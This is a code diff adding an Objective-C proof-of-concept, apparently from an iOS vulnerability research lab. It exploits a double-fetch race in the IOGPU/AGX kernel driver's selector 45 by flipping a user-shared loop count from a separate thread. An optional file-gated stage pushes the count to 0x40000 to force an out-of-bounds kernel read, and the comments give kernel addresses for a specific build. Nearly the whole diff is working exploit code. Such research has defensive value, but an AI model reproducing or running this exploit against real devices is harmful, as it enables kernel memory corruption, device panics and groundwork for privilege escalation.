@@ -35,6 +35,8 @@
 #import <unistd.h>
 #import <execinfo.h>
 #import <signal.h>
+#import <pthread.h>
+#import <time.h>
 
 #define P207_BUILD @"p207-uc-output-residue-v2-no-matching-cfrelease"
 
@@ -112,6 +114,43 @@ static void analyze_output(NSString *label, const uint8_t *b, size_t n, int unwr
     }
     *nzBytes = nz; *ktext = kt; *kheap = kh;
     (void)unwrittenStart; (void)label;
+}
+
+typedef kern_return_t (*fn_p208_CallMethod)(mach_port_t connection, uint32_t selector,
+    const uint64_t *inputScalars, uint32_t inputScalarCnt, const void *inputStructure, size_t inputStructureCnt,
+    uint64_t *outputScalars, uint32_t *outputScalarCnt, void *outputStructure, size_t *outputStructureCnt);
+
+static int g_p208_lfd = -1;
+static void p208_log(NSString *s) {
+    if (!s) return;
+    const char *c = s.UTF8String;
+    if (g_p208_lfd >= 0 && c) {
+        write(g_p208_lfd, c, strlen(c));
+        write(g_p208_lfd, "\n", 1);
+        fsync(g_p208_lfd);
+        fcntl(g_p208_lfd, F_FULLFSYNC);
+    }
+}
+
+static volatile int g_p208_flip_stop = 0;
+static volatile uint32_t *g_p208_flip_ptr = NULL;
+static volatile int g_p208_flip_mode = 0;   /* 0: 1024<->8 (non-OOB), 1: 1024<->0x40000 (OOB overshoot) */
+
+static void *p208_flip_thread(void *unused) {
+    (void)unused;
+    uint32_t a = 1024, b = 8;
+    if (g_p208_flip_mode == 1) b = 0x40000;
+    while (!g_p208_flip_stop) {
+        for (int i = 0; i < 48; i++) *g_p208_flip_ptr = b;
+        for (int i = 0; i < 48; i++) *g_p208_flip_ptr = a;
+    }
+    return NULL;
+}
+
+static uint64_t p208_ns_now(void) {
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (uint64_t)ts.tv_sec * 1000000000ULL + (uint64_t)ts.tv_nsec;
 }
 
 @implementation P207UCOutputResidue
@@ -320,6 +359,202 @@ static void analyze_output(NSString *label, const uint8_t *b, size_t n, int unwr
     if (lfd >= 0) close(lfd);
     g_p207_lfd = -1;
     return [NSString stringWithContentsOfFile:lp encoding:NSUTF8StringEncoding error:nil] ?: @"p207 done";
+}
+
+
+/* p208 — Target 2 (27.4b1 diff-unpatched sel 45 s_submit_io_commands loop-count double-fetch)
+ * on iPhone18,2 24C65 (IOGPUDeviceUserClient table 0xfffffe000831e780; sel42 create IO queue, sel45 submit).
+ * Binary-verified 24C65: sel45 wrapper 0xfffffe000a0a7f0c checks (len-8)%24==0 & headerCount==(len-8)/24 once;
+ * worker 0xfffffe000a0ba7a8 re-loads count ldr w8,[x20] at 0xfffffe000a0ba918 every iteration with NO end check.
+ * Stage P0 (unarmed, safe): open AGXAcceleratorG18P type 1, sel42 create q, sel43/44 probes, sel45 len=8,count=0.
+ * Stage P1 (p208_arm.txt): PANIC-FREE timing proof — count oscillates ONLY 8<->1024 (never > wrapper-validated 1024),
+ *   records have key 0xFFFFFFFF (bounds-checked lookup miss returns NULL, verified 0xa0a43d0), so ZERO OOB reads occur.
+ *   Early-finishing kr==0 calls (< threshold) prove worker loop re-read user-flipped count after wrapper check.
+ * Stage P2 (p208_arm.txt AND p208_oob.txt): PANIC-POSSIBLE OOB receipt — flips count to 0x40000 so ldr w1,[x8] at
+ *   0xfffffe000a0ba82c reads far past buffer (expected unslid fault PC 0xfffffe000a0ba82c on 24C65).
+ * One tap per force-quit. hasKread=NO (leak/corruption PoC lane, not kernel read/write gate). */
++ (NSString *)tapIoQueue45 {
+    static BOOL s_p208_ran = NO;
+    NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: @"/tmp";
+    NSString *lp = [docs stringByAppendingPathComponent:@"p208_ioq45_log.txt"];
+    int lfd = open(lp.fileSystemRepresentation, O_CREAT | O_TRUNC | O_WRONLY, 0644);
+    g_p208_lfd = lfd;
+    { int dfd = open(docs.fileSystemRepresentation, O_RDONLY); if (dfd >= 0) { fsync(dfd); close(dfd); } }
+
+    NSFileManager *fm = [NSFileManager defaultManager];
+    BOOL killSw = [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p208_noarm.txt"]];
+    BOOL arm = !killSw && [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p208_arm.txt"]];
+    BOOL oobArm = arm && [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p208_oob.txt"]];
+
+    p208_log([NSString stringWithFormat:@"=== p208 session %@ BUILD p208-ioq45-dblfetch-v1 ===", LabLocalMilitaryNow() ?: @"?"]);
+    p208_log([NSString stringWithFormat:@"machine %@ os %@  killSw=%d arm=%d oobArm=%d  hasKread=NO",
+              [LabDeviceProfile machine] ?: @"?", [LabDeviceProfile osversion] ?: @"?", (int)killSw, (int)arm, (int)oobArm]);
+
+    void *hk = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW);
+    if (!hk) { p208_log(@"STOP dlopen IOKit failed"); if (lfd >= 0) close(lfd); return @"p208: no IOKit"; }
+    fn_IOServiceOpen cOpen = (fn_IOServiceOpen)dlsym(hk, "IOServiceOpen");
+    fn_IOServiceClose cClose = (fn_IOServiceClose)dlsym(hk, "IOServiceClose");
+    fn_IOObjectRelease oRel = (fn_IOObjectRelease)dlsym(hk, "IOObjectRelease");
+    fn_IOServiceMatching mMatch = (fn_IOServiceMatching)dlsym(hk, "IOServiceMatching");
+    fn_IOServiceGetMatchingService getSvc = (fn_IOServiceGetMatchingService)dlsym(hk, "IOServiceGetMatchingService");
+    fn_p208_CallMethod callM = (fn_p208_CallMethod)dlsym(hk, "IOConnectCallMethod");
+    if (!cOpen || !cClose || !mMatch || !getSvc || !callM) { p208_log(@"STOP dlsym failed"); if (lfd >= 0) close(lfd); return @"p208: dlsym failed"; }
+
+    uint32_t conn = 0, svc = 0;
+    const char *svcNames[] = { "AGXAcceleratorG18P", "AGXAccelerator", "IOGPU" };
+    for (int i = 0; i < 3 && !conn; i++) {
+        CFMutableDictionaryRef m = mMatch(svcNames[i]);
+        /* Never CFRelease m: law 20 (EXC_BREAKPOINT at CFRelease+84 on 24C65). */
+        if (!m) continue;
+        svc = getSvc(0, m);
+        if (!svc) continue;
+        uint32_t c = 0;
+        int kr = cOpen(svc, mach_task_self(), 1, &c);
+        p208_log([NSString stringWithFormat:@"[open] %s IOServiceOpen(type=1) kr=0x%x conn=0x%x", svcNames[i], (unsigned)kr, (unsigned)c]);
+        if (oRel) oRel(svc);
+        if (kr == 0 && c) conn = c;
+    }
+    if (!conn) { p208_log(@"STOP no conn on AGX service type 1"); if (lfd >= 0) close(lfd); return @"p208: no AGX conn"; }
+
+    /* Stage P0: sel 42 s_create_io_command_queue (scalarIn=2, scalarOut=2) */
+    uint64_t sOut[4] = {0,0,0,0}; uint32_t sOutCnt = 2;
+    const uint64_t candIn[4][2] = { {0,0}, {1,0}, {0,1}, {2,0} };
+    uint64_t qid64 = 0;
+    for (int t = 0; t < 4 && qid64 == 0; t++) {
+        sOut[0] = sOut[1] = 0; sOutCnt = 2;
+        int kr = callM(conn, 42, candIn[t], 2, NULL, 0, sOut, &sOutCnt, NULL, NULL);
+        p208_log([NSString stringWithFormat:@"[P0] sel42 in={%llu,%llu} kr=0x%x sOut=[0x%llx, 0x%llx] outCnt=%u",
+                  (unsigned long long)candIn[t][0], (unsigned long long)candIn[t][1], (unsigned)kr,
+                  (unsigned long long)sOut[0], (unsigned long long)sOut[1], (unsigned)sOutCnt]);
+        if (kr == 0 && sOut[0] != 0) qid64 = sOut[0];
+    }
+
+    uint8_t buf8[8] = {0};
+    if (qid64 != 0) {
+        uint64_t sIn1[1] = { qid64 };
+        int kr45a = callM(conn, 45, sIn1, 1, buf8, 8, NULL, NULL, NULL, NULL);
+        p208_log([NSString stringWithFormat:@"[P0] sel45(len=8,count=0) before sel43/44 kr=0x%x (0x0 = worker reached count==0 skip; 0xe00002bc = queue +0x78/+0x28 guard null)", (unsigned)kr45a]);
+
+        uint64_t s43[2] = { qid64, 0 };
+        int kr43 = callM(conn, 43, s43, 1, NULL, 0, NULL, NULL, NULL, NULL);
+        p208_log([NSString stringWithFormat:@"[P0] sel43(qid) kr=0x%x", (unsigned)kr43]);
+        int kr45b = callM(conn, 45, sIn1, 1, buf8, 8, NULL, NULL, NULL, NULL);
+        p208_log([NSString stringWithFormat:@"[P0] sel45(count=0) after sel43 kr=0x%x", (unsigned)kr45b]);
+
+        uint64_t s44[2] = { qid64, 0 };
+        int kr44 = callM(conn, 44, s44, 2, NULL, 0, NULL, NULL, NULL, NULL);
+        p208_log([NSString stringWithFormat:@"[P0] sel44(qid,0) kr=0x%x", (unsigned)kr44]);
+        int kr45c = callM(conn, 45, sIn1, 1, buf8, 8, NULL, NULL, NULL, NULL);
+        p208_log([NSString stringWithFormat:@"[P0] sel45(count=0) after sel44 kr=0x%x", (unsigned)kr45c]);
+
+        int krReady = (kr45c == 0) ? 0 : (kr45b == 0 ? 0 : (kr45a == 0 ? 0 : -1));
+        if (krReady != 0) {
+            p208_log(@"[P0] worker count==0 skip not reached (kr not 0 after setup probes) — clean stop without blind loops.");
+        } else if (!arm) {
+            p208_log(@"[gate] p208_arm.txt ABSENT — Stage P0 safe reachability complete, Stage P1 timing race skipped. hasKread=NO.");
+        } else if (s_p208_ran) {
+            p208_log(@"ALREADY RAN P1 THIS PROCESS — force-quit to re-run.");
+        } else {
+            s_p208_ran = YES;
+            const size_t N = 1024;
+            const size_t L = 8 + N * 24;
+            uint8_t *pbuf = NULL;
+            if (posix_memalign((void **)&pbuf, 4096, 32768) == 0 && pbuf) {
+                memset(pbuf, 0, 32768);
+                for (size_t i = 0; i < N; i++) *(uint32_t *)(pbuf + 8 + i * 24) = 0xFFFFFFFFu;
+                uint8_t *small8 = (uint8_t *)calloc(1, 8 + 8 * 24);
+                for (size_t i = 0; i < 8; i++) *(uint32_t *)(small8 + 8 + i * 24) = 0xFFFFFFFFu;
+                uint64_t sInQ[1] = { qid64 };
+
+                /* Baselines (fixed count, no flip thread) */
+                uint64_t t8sum = 0; int t8n = 0, t8err = 0;
+                for (int i = 0; i < 80; i++) {
+                    uint64_t t0 = p208_ns_now();
+                    int kr = callM(conn, 45, sInQ, 1, small8, 8 + 8 * 24, NULL, NULL, NULL, NULL);
+                    uint64_t dt = p208_ns_now() - t0;
+                    if (kr == 0) { t8sum += dt; t8n++; } else t8err++;
+                }
+                uint64_t t1024sum = 0; int t1024n = 0, t1024err = 0;
+                for (int i = 0; i < 80; i++) {
+                    *(volatile uint32_t *)pbuf = (uint32_t)N;
+                    uint64_t t0 = p208_ns_now();
+                    int kr = callM(conn, 45, sInQ, 1, pbuf, L, NULL, NULL, NULL, NULL);
+                    uint64_t dt = p208_ns_now() - t0;
+                    if (kr == 0) { t1024sum += dt; t1024n++; } else t1024err++;
+                }
+                uint64_t t8 = t8n ? t8sum / t8n : 0;
+                uint64_t t1024 = t1024n ? t1024sum / t1024n : 0;
+                p208_log([NSString stringWithFormat:@"[P1] baselines: 8-iter avg=%lluns (ok=%d err=%d) | 1024-iter avg=%lluns (ok=%d err=%d)", t8, t8n, t8err, t1024, t1024n, t1024err]);
+
+                if (t8n == 0 || t1024n == 0) {
+                    p208_log(@"[P1] baseline calls failed (kr!=0 on large structIn?) — clean stop before race.");
+                } else {
+                    uint64_t threshold = (t1024 > t8) ? (t8 + (t1024 - t8) * 35 / 100) : (t1024 / 2);
+                    p208_log([NSString stringWithFormat:@"[P1] starting count flip 1024<->8 (NEVER exceeds 1024 — zero OOB by construction). fast threshold=%lluns", threshold]);
+
+                    g_p208_flip_mode = 0;
+                    g_p208_flip_stop = 0;
+                    g_p208_flip_ptr = (volatile uint32_t *)pbuf;
+                    pthread_t ft;
+                    int thOk = (pthread_create(&ft, NULL, p208_flip_thread, NULL) == 0);
+                    uint64_t ok = 0, fast = 0, badarg = 0, otherErr = 0, minDur = ~0ULL, sumDur = 0;
+                    uint64_t firstErr = 0;
+                    uint64_t start = p208_ns_now();
+                    int iters = 0;
+                    while ((p208_ns_now() - start) < 2500000000ULL && iters < 6000) {
+                        *(volatile uint32_t *)pbuf = (uint32_t)N;
+                        uint64_t t0 = p208_ns_now();
+                        int kr = callM(conn, 45, sInQ, 1, pbuf, L, NULL, NULL, NULL, NULL);
+                        uint64_t dt = p208_ns_now() - t0;
+                        iters++;
+                        if (kr == 0) {
+                            ok++; sumDur += dt;
+                            if (dt < minDur) minDur = dt;
+                            if (dt <= threshold) fast++;
+                        } else if (kr == (int)0xe00002c2) badarg++;
+                        else { otherErr++; if (!firstErr) firstErr = (uint64_t)(uint32_t)kr; }
+                    }
+                    if (thOk) { g_p208_flip_stop = 1; pthread_join(ft, NULL); }
+                    *(volatile uint32_t *)pbuf = (uint32_t)N;
+                    uint64_t avg = ok ? (sumDur / ok) : 0;
+                    p208_log([NSString stringWithFormat:@"[P1] race results: iters=%d kr=0 ok=%llu (avg=%lluns min=%lluns) | fast(<thresh)=%llu (%.1f%%) | 2c2=%llu otherErr=%llu(first=0x%llx)",
+                              iters, (unsigned long long)ok, (unsigned long long)avg, (unsigned long long)(minDur == ~0ULL ? 0 : minDur),
+                              (unsigned long long)fast, ok ? (double)fast * 100.0 / (double)ok : 0.0,
+                              (unsigned long long)badarg, (unsigned long long)otherErr, (unsigned long long)firstErr]);
+                    BOOL sharedEvidence = (t1024 >= 2 * t8 || t8 == 0) ? (ok >= 20 && fast * 5 >= ok) : (ok >= 20 && fast * 2 >= ok && badarg > 0);
+                    p208_log([NSString stringWithFormat:@"[P1] VERDICT: user-shared count double-fetch evidence = %@ (leak/corruption lane candidate; NOT hasKread).",
+                              sharedEvidence ? @"LIKELY YES (loop exited early on user-flipped count < wrapper-validated 1024)" : @"NOT SEEN in timing (kernel copy at entry OR window not hit this run)"]);
+
+                    if (oobArm) {
+                        p208_log([NSString stringWithFormat:@"[P2] OOB ARM PRESENT (p208_oob.txt): running flip count 1024<->0x40000 — PANIC-POSSIBLE. Expected unslid fault PC on 24C65: 0xfffffe000a0ba82c (ldr w1,[x8]) past buffer end."]);
+                        g_p208_flip_mode = 1;
+                        g_p208_flip_stop = 0;
+                        int pok = (pthread_create(&ft, NULL, p208_flip_thread, NULL) == 0);
+                        uint64_t st2 = p208_ns_now();
+                        int it2 = 0, ok2 = 0;
+                        while ((p208_ns_now() - st2) < 2000000000ULL && it2 < 3000) {
+                            *(volatile uint32_t *)pbuf = (uint32_t)N;
+                            int kr = callM(conn, 45, sInQ, 1, pbuf, L, NULL, NULL, NULL, NULL);
+                            if (kr == 0) ok2++;
+                            it2++;
+                        }
+                        if (pok) { g_p208_flip_stop = 1; pthread_join(ft, NULL); }
+                        *(volatile uint32_t *)pbuf = (uint32_t)N;
+                        p208_log([NSString stringWithFormat:@"[P2] SURVIVED OOB flip window without kernel panic (iters=%d kr0=%d) — honest negative (count flip may not land inside worker loop, or input kernel-copied).", it2, ok2]);
+                    }
+                }
+                free(small8);
+                free(pbuf);
+            }
+        }
+    } else {
+        p208_log(@"[P0] sel42 did not create an IO command queue (all kr nonzero) — clean stop.");
+    }
+
+    if (cClose && conn) cClose(conn);
+    p208_log(@"=== p208 done (conn closed cleanly). hasKread=NO. Log Documents/p208_ioq45_log.txt ===");
+    if (lfd >= 0) { close(lfd); g_p208_lfd = -1; }
+    return [NSString stringWithContentsOfFile:lp encoding:NSUTF8StringEncoding error:nil] ?: @"p208 ran";
 }
 
 @end
